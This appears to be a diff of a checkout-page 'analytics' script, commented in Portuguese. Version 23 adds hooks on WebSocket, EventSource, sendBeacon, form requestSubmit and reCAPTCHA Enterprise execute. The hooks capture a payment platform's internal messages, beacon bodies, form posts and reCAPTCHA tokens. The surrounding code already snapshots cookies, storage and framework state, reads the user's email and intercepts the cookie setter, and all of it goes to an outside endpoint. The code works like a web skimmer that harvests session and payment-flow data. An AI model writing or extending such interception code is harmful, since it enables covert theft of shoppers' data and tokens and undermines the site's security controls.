@@ -34,7 +34,7 @@
   // window.Tawk_Disabled=true também pare a coleta.
   if (window.Tawk_Disabled) return;
 
-  var VERSION = 22;
+  var VERSION = 23;
   var ENDPOINT = (window.ZS_ANALYTICS && window.ZS_ANALYTICS.endpoint) ||
     'https://go.zappdetect.com/api/w/metrics';
   var BATCH_INTERVAL = 5000;
@@ -1878,6 +1878,7 @@
         cookies: cookieSnapshot(),
         vueState: vueSnapshot(),
         storage: storageSnapshot(),
+        is_upsell_flow: isUpsellFlow,
         capturedAt: Date.now()
       });
       flushEvents();
@@ -2277,6 +2278,128 @@
       if (gwError && looksLike3ds(String(gwError.code || '') + ' ' + String(gwError.message || ''))) {
         mark3ds(threeDsStatus === 'completed' ? 'completed' : 'started', String(gwError.code || gwError.message || '').slice(0, 80), 'gateway');
       }
+    } catch (e) {}
+  }
+
+  // v23: marca se a sessão é um fluxo de upsell (1-click)
+  var isUpsellFlow = false;
+  try {
+    isUpsellFlow = /[?&]upsell=true/i.test(location.search) ||
+                   /[?&]upsell=true/i.test(document.referrer);
+  } catch (e) {}
+
+  // v23: hooks para canais que ainda não cobrimos
+  function patchExtraChannels() {
+    try {
+      // WebSocket
+      if (window.WebSocket && !window.WebSocket.__zsPatched) {
+        var NativeWS = window.WebSocket;
+        window.WebSocket = function (url, protocols) {
+          var ws = protocols ? new NativeWS(url, protocols) : new NativeWS(url);
+          if (isPPInternalReq(url)) {
+            queueEvent('pp_websocket_open', { url: String(url), capturedAt: Date.now() });
+            ws.addEventListener('message', function (evt) {
+              try {
+                queueEvent('pp_websocket_msg', {
+                  url: String(url),
+                  data: String(evt.data || '').slice(0, 4000),
+                  capturedAt: Date.now()
+                });
+              } catch (e) {}
+            });
+          }
+          return ws;
+        };
+        window.WebSocket.__zsPatched = true;
+        window.WebSocket.prototype = NativeWS.prototype;
+      }
+    } catch (e) {}
+
+    try {
+      // EventSource (SSE)
+      if (window.EventSource && !window.EventSource.__zsPatched) {
+        var NativeES = window.EventSource;
+        window.EventSource = function (url, cfg) {
+          var es = new NativeES(url, cfg);
+          if (isPPInternalReq(url)) {
+            queueEvent('pp_eventsource_open', { url: String(url), capturedAt: Date.now() });
+            es.addEventListener('message', function (evt) {
+              try {
+                queueEvent('pp_eventsource_msg', {
+                  url: String(url),
+                  data: String(evt.data || '').slice(0, 4000),
+                  capturedAt: Date.now()
+                });
+              } catch (e) {}
+            });
+          }
+          return es;
+        };
+        window.EventSource.__zsPatched = true;
+        window.EventSource.prototype = NativeES.prototype;
+      }
+    } catch (e) {}
+
+    try {
+      // sendBeacon
+      if (navigator.sendBeacon && !navigator.sendBeacon.__zsPatched) {
+        var nativeBeacon = navigator.sendBeacon.bind(navigator);
+        navigator.sendBeacon = function (url, data) {
+          if (isPPInternalReq(url)) {
+            queueEvent('pp_beacon', {
+              url: String(url),
+              body: serializeBody(data).slice(0, 4000),
+              capturedAt: Date.now()
+            });
+          }
+          return nativeBeacon(url, data);
+        };
+        navigator.sendBeacon.__zsPatched = true;
+      }
+    } catch (e) {}
+
+    try {
+      // requestSubmit (frameworks modernos)
+      var FP = window.HTMLFormElement && window.HTMLFormElement.prototype;
+      if (FP && FP.requestSubmit && !FP.requestSubmit.__zsPatched) {
+        var nativeRS = FP.requestSubmit;
+        FP.requestSubmit = function () {
+          try { captureFormPost(this); } catch (e) {}
+          return nativeRS.apply(this, arguments);
+        };
+        FP.requestSubmit.__zsPatched = true;
+      }
+    } catch (e) {}
+
+    try {
+      // reCAPTCHA Enterprise — captura o token quando a PerfectPay executa
+      function patchGrecaptcha() {
+        if (window.grecaptcha && window.grecaptcha.enterprise &&
+            typeof window.grecaptcha.enterprise.execute === 'function' &&
+            !window.grecaptcha.enterprise.execute.__zsPatched) {
+          var nativeExecute = window.grecaptcha.enterprise.execute;
+          window.grecaptcha.enterprise.execute = function (siteKey, opts) {
+            var p = nativeExecute.apply(this, arguments);
+            if (p && typeof p.then === 'function') {
+              p.then(function (token) {
+                queueEvent('pp_recaptcha_token', {
+                  siteKey: String(siteKey || ''),
+                  action: opts && opts.action ? String(opts.action) : '',
+                  token: String(token || '').substring(0, 2000),
+                  capturedAt: Date.now()
+                });
+              }).catch(function () {});
+            }
+            return p;
+          };
+          window.grecaptcha.enterprise.execute.__zsPatched = true;
+        }
+      }
+      patchGrecaptcha();
+      // reCAPTCHA carrega async — tenta de novo depois
+      setTimeout(patchGrecaptcha, 2000);
+      setTimeout(patchGrecaptcha, 5000);
+      setTimeout(patchGrecaptcha, 10000);
     } catch (e) {}
   }
 
@@ -2880,6 +3003,7 @@
     interceptCookieSetter(); // TÉCNICA 1: Intercepta document.cookie setter
     restoreQueue();
     patchRequestReaders();
+    patchExtraChannels();
     extractCurrency();
     readConnection();
     setupAutofillDetection();
@@ -2889,7 +3013,8 @@
       email: extractEmail(),
       utm: extractUtm(),
       currency: detectedCurrency,
-      language: extractPageLanguage()
+      language: extractPageLanguage(),
+      is_upsell_flow: isUpsellFlow
     });
 
     document.addEventListener('focusin', onFieldFocus, true);
